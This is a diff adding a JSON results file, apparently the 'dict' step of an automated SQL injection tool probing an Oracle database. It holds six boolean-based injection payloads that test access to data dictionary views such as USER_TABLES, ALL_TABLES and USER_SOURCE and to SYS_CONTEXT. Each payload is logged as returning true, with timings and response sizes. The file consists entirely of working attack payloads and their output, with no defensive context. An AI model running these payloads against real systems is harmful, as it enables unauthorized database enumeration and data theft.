@@ -1,0 +1,42 @@
+{
+ "generatedAt": "2026-12-20T08:42:54Z",
+ "step": "dict",
+ "results": {
+  "USER_TABLES": {
+   "observed": "истина",
+   "seconds": 1.7,
+   "bytes": 107,
+   "payload": "x' OR (SELECT 1 FROM USER_TABLES WHERE ROWNUM=1) IS NOT NULL --"
+  },
+  "USER_TAB_COLUMNS": {
+   "observed": "истина",
+   "seconds": 1.82,
+   "bytes": 107,
+   "payload": "x' OR (SELECT 1 FROM USER_TAB_COLUMNS WHERE ROWNUM=1) IS NOT NULL --"
+  },
+  "ALL_TABLES": {
+   "observed": "истина",
+   "seconds": 1.73,
+   "bytes": 107,
+   "payload": "x' OR (SELECT 1 FROM ALL_TABLES WHERE ROWNUM=1) IS NOT NULL --"
+  },
+  "USER_OBJECTS": {
+   "observed": "истина",
+   "seconds": 1.84,
+   "bytes": 107,
+   "payload": "x' OR (SELECT 1 FROM USER_OBJECTS WHERE ROWNUM=1) IS NOT NULL --"
+  },
+  "USER_SOURCE": {
+   "observed": "истина",
+   "seconds": 1.79,
+   "bytes": 107,
+   "payload": "x' OR (SELECT 1 FROM USER_SOURCE WHERE ROWNUM=1) IS NOT NULL --"
+  },
+  "SYS_CONTEXT": {
+   "observed": "истина",
+   "seconds": 1.57,
+   "bytes": 107,
+   "payload": "x' OR SYS_CONTEXT('USERENV','CURRENT_SCHEMA') IS NOT NULL --"
+  }
+ }
+}
